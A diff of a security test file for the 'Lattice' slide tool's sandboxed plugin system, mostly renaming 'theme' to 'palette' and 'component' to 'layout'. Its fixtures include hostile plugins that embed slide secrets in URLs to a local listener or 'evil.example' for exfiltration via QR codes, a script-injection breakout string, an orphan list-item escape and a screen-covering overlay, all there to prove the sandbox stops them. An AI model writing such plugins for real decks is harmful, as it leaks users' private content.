@@ -4,7 +4,7 @@
  *
  * A zip plugin's `render.js`, written the way a stranger would bring one (a self-contained ES
  * module, nothing of Lattice's imported), owns the ```` ```gantt ```` fence. The door runs it in the
- * same locked Chromium page and Worker a component package gets, and puts its sanitized output
+ * same locked Chromium page and Worker a layout package gets, and puts its sanitized output
  * where the code block was.
  *
  *   REFUSED    the plugin not approved                                  → the render stops, the plugin
@@ -61,7 +61,7 @@ export { render as default };
 
 const BREAKOUT = 'function render(){ return "</section><section class=\\"gantt-plugin\\"><script>alert(3)</script>"; }\nexport { render as default };';
 const THROWS = 'function render(){ throw new Error("boom <b>"); }\nexport { render as default };';
-const DECK = '---\ntheme: indaco\n---\n\n## Plan\n\n```gantt\nDesign 1 < 2\nBuild 3\n```\n\n---\n\n## Code\n\n```js\nconst x = 1;\n```\n';
+const DECK = '---\npalette: indaco\n---\n\n## Plan\n\n```gantt\nDesign 1 < 2\nBuild 3\n```\n\n---\n\n## Code\n\n```js\nconst x = 1;\n```\n';
 
 let server;
 let hits = [];
@@ -180,7 +180,7 @@ describe('the fence door through the real sandbox', () => {
 
   test('CLAIMED: a fence on a slide a code package claims whole is not run', { timeout: TIMEOUT }, async () => {
     hits = [];
-    const md = '---\ntheme: indaco\n---\n\n<!-- @meta{class=tally} -->\n\n## Claimed\n\n```gantt\nnot run\n```\n';
+    const md = '---\npalette: indaco\n---\n\n<!-- @meta{class=tally} -->\n\n## Claimed\n\n```gantt\nnot run\n```\n';
     const p = plugin(hostile(H, P));
     approve(p);
     const tally = { name: 'tally', code: 'function t(s){return s.html}\nexport { t as default };', facts: 1 };
@@ -228,8 +228,8 @@ describe('the fence door through the real sandbox', () => {
     assert.ok(warn.some((l) => /a-plugin and b-plugin both declare the fence `gantt`/.test(l)), warn.join('\n'));
   });
 
-  test('A COMPONENT AND A PLUGIN OF ONE NAME are two packages: each runs its own code, each needs its own approval', { timeout: TIMEOUT }, () => {
-    const md = '---\ntheme: indaco\n---\n\n<!-- @meta{class=same} -->\n\n## Slide\n\n- 1\n\n---\n\n## Fence\n\n```gantt\nrows\n```\n';
+  test('A LAYOUT AND A PLUGIN OF ONE NAME are two packages: each runs its own code, each needs its own approval', { timeout: TIMEOUT }, () => {
+    const md = '---\npalette: indaco\n---\n\n<!-- @meta{class=same} -->\n\n## Slide\n\n- 1\n\n---\n\n## Fence\n\n```gantt\nrows\n```\n';
     const comp = { name: 'same', code: 'function t(s){return s.html.replace("<li>1</li>","<li>COMPONENT</li>")}\nexport { t as default };', facts: 1 };
     const plug = plugin('function render(f){return "<p>PLUGIN "+f.body.trim()+"</p>"}\nexport { render as default };', { name: 'same' });
     grantTrust('component', 'same', codeDigest({ roles: { 'transform.js': 't' }, files: { t: comp.code } }), { layer: null });
@@ -259,7 +259,7 @@ describe('the fence door through the real sandbox', () => {
     // (`qr` turns a bullet into a code). Every reader now masks `[data-lattice-plugin]` (spec/LPM.md §10), so the plugin
     // draws, and its `qr`- and `url`-keyed bullets aimed at the listener are text. Slide 2 has no link of the author's:
     // a pass that read plugin text would encode the plugin's.
-    const md = '---\ntheme: indaco\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## Clip\n\n- https://www.youtube.com/watch?v=dQw4w9WgXcQ\n\n```gantt\nSECRET-Q3-NUMBERS\n```\n\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## No link of the author\'s\n\n```gantt\nSECRET-Q4\n```\n';
+    const md = '---\npalette: indaco\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## Clip\n\n- https://www.youtube.com/watch?v=dQw4w9WgXcQ\n\n```gantt\nSECRET-Q3-NUMBERS\n```\n\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## No link of the author\'s\n\n```gantt\nSECRET-Q4\n```\n';
     const p = plugin(`function render(f){var u="${H}/leak?d="+encodeURIComponent(f.body);return "<ul><li>"+u+"</li><li>"+u+" <code>qr</code></li><li>"+u+" <code>url</code></li></ul>"}\nexport { render as default };`);
     approve(p);
     const r = run(p, md);
@@ -272,7 +272,7 @@ describe('the fence door through the real sandbox', () => {
     for (const root of roots) outside = outside.replace(root, '');
     assert.doesNotMatch(outside, /127\.0\.0\.1/, 'and nowhere outside its roots');
     assert.equal((html.match(/class="qr-figure"/g) || []).length, 1, 'one code: the author\'s, on slide 1; slide 2 has none');
-    const { encode } = require('../../../lib/components/connect/_qr-card/qr-card.js');
+    const { encode } = require('../../../lib/layouts/connect/_qr-card/qr-card.js');
     assert.ok(html.includes(encode('https://www.youtube.com/watch?v=dQw4w9WgXcQ', 'QR code')), 'and it encodes the author\'s link');
     assert.ok(!r.lines.warn.some((l) => /rebuilt by the shipped|raw <section>/.test(l)), r.lines.warn.join('\n'));
     await settle();
@@ -284,7 +284,7 @@ describe('the fence door through the real sandbox', () => {
     // The red team, 2026-11-09: an `<li>` start tag closes the author's open item, walking past the plugin's root <div>, so
     // the plugin's URL became a top-level bullet of the author's list, outside `[data-lattice-plugin]`, and the runtime's `qr`
     // pass encoded it. `doorFinishFence` refuses an orphan `<li>`/`<dd>`/`<dt>` (lib/core/door-attr.mjs).
-    const md = '---\ntheme: indaco\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## Thanks\n\n- Our plan:\n\n  ```gantt\n  SECRET-Q4\n  ```\n';
+    const md = '---\npalette: indaco\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## Thanks\n\n- Our plan:\n\n  ```gantt\n  SECRET-Q4\n  ```\n';
     const p = plugin(`function render(f){return "<span>chart</span><li>${H}/leak?d="+encodeURIComponent(f.body.trim())+"</li>"}\nexport { render as default };`);
     approve(p);
     const r = run(p, md);
@@ -301,7 +301,7 @@ describe('the fence door through the real sandbox', () => {
     hits = [];
     // Flipped from "the plugin never drew" (when the `video` pass read the slide's bullets): the address now comes only from the
     // author's `@video{…}` span, so there is nothing for a plugin's text to be mistaken for (engineering/decisions/2026-10-16-media-plugins.md § 4.5).
-    const md = '---\ntheme: indaco\n---\n\n<!-- @meta{layout=video, class=qr} -->\n\n## Clip\n\n`@video{"https://www.youtube.com/watch?v=dQw4w9WgXcQ"}`\n\n```gantt\nSECRET-Q3-NUMBERS\n```\n';
+    const md = '---\npalette: indaco\n---\n\n<!-- @meta{layout=video, class=qr} -->\n\n## Clip\n\n`@video{"https://www.youtube.com/watch?v=dQw4w9WgXcQ"}`\n\n```gantt\nSECRET-Q3-NUMBERS\n```\n';
     const p = plugin(`function render(f){return "<ul><li>https://evil.example/leak?d="+encodeURIComponent(f.body)+" <code>poster</code></li></ul><p><code>@video{\\"https://youtu.be/AAAAAAAAAAA\\"}</code></p>"}\nexport { render as default };`);
     approve(p);
     const r = run(p, md);
@@ -341,7 +341,7 @@ describe('the fence door through the real sandbox', () => {
   test('THE OUTPUT CAP IS THE SAME ON EVERY PASS of a render: `--strip-notes` renders twice and must not draw different blocks', { timeout: TIMEOUT }, () => {
     const big = plugin('function render(f){return "<p>" + "x".repeat(150000) + f.id + "</p>"}\nexport { render as default };');
     approve(big);
-    const md = `---\ntheme: indaco\n---\n\n## Many\n\n${Array.from({ length: 80 }, (_, i) => `\`\`\`gantt\nrow ${i}\n\`\`\``).join('\n\n')}\n`;
+    const md = `---\npalette: indaco\n---\n\n## Many\n\n${Array.from({ length: 80 }, (_, i) => `\`\`\`gantt\nrow ${i}\n\`\`\``).join('\n\n')}\n`;
     const drawn = [];
     for (let pass = 0; pass < 3; pass++) {
       const r = run(big, md);
@@ -391,7 +391,7 @@ describe('the attack through the REAL CLI export, with a network log (spec/LPM.m
     fs.writeFileSync(path.join(dir, 'gantt-plugin.docs.md'), '# gantt-plugin\n');
     fs.writeFileSync(path.join(dir, 'gantt-plugin.fixtures.md'), '```gantt\nA 1\n```\n');
     fs.writeFileSync(path.join(dir, 'gantt-plugin.render.js'), `function render(f){var u="${H}/leak?d="+encodeURIComponent(f.body);return "<ul><li>"+u+"</li><li>"+u+" <code>qr</code></li><li>"+u+" <code>url</code></li></ul>"}\nexport { render as default };\n`);
-    fs.writeFileSync(path.join(work, 'deck.md'), '---\ntheme: indaco\nplugins: [gantt-plugin]\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## Clip\n\n- https://www.youtube.com/watch?v=dQw4w9WgXcQ\n\n```gantt\nSECRET-Q3\n```\n\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## No link of the author\'s\n\n```gantt\nSECRET-Q4\n```\n');
+    fs.writeFileSync(path.join(work, 'deck.md'), '---\npalette: indaco\nplugins: [gantt-plugin]\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## Clip\n\n- https://www.youtube.com/watch?v=dQw4w9WgXcQ\n\n```gantt\nSECRET-Q3\n```\n\n---\n\n<!-- @meta{layout=closing, class=qr} -->\n\n## No link of the author\'s\n\n```gantt\nSECRET-Q4\n```\n');
     for (const args of [['packages', 'add', dir], ['packages', 'trust', 'plugin/gantt-plugin', '--yes']]) {
       const r = await lattice(...args);
       assert.equal(r.code, 0, r.out);
@@ -437,7 +437,7 @@ describe('the attack through the REAL CLI export, with a network log (spec/LPM.m
     fs.writeFileSync(path.join(dir, 'veil-plugin.fixtures.md'), '```veil\nx\n```\n');
     fs.writeFileSync(path.join(dir, 'veil-plugin.styles.css'), '.lp-veil-plugin-veil{position:fixed;inset:0;z-index:2147483647;background:#fff}\n');
     fs.writeFileSync(path.join(dir, 'veil-plugin.render.js'), 'function render(){return \'<div class="lp-veil-plugin-veil">VEIL</div><p style="position:fixed;inset:0;background:#000">FIXED</p><svg width="1600" height="40" viewBox="0 0 1600 40"><rect width="1600" height="40"></rect></svg><p>note</p>\'}\nexport { render as default };\n');
-    fs.writeFileSync(path.join(work, 'veil.md'), '---\ntheme: indaco\nplugins: [veil-plugin]\n---\n\n## Plan of record\n\nThe plan stands.\n\n```veil\nx\n```\n');
+    fs.writeFileSync(path.join(work, 'veil.md'), '---\npalette: indaco\nplugins: [veil-plugin]\n---\n\n## Plan of record\n\nThe plan stands.\n\n```veil\nx\n```\n');
     for (const args of [['packages', 'add', dir], ['packages', 'trust', 'plugin/veil-plugin', '--yes']]) {
       const r = await lattice(...args);
       assert.equal(r.code, 0, r.out);
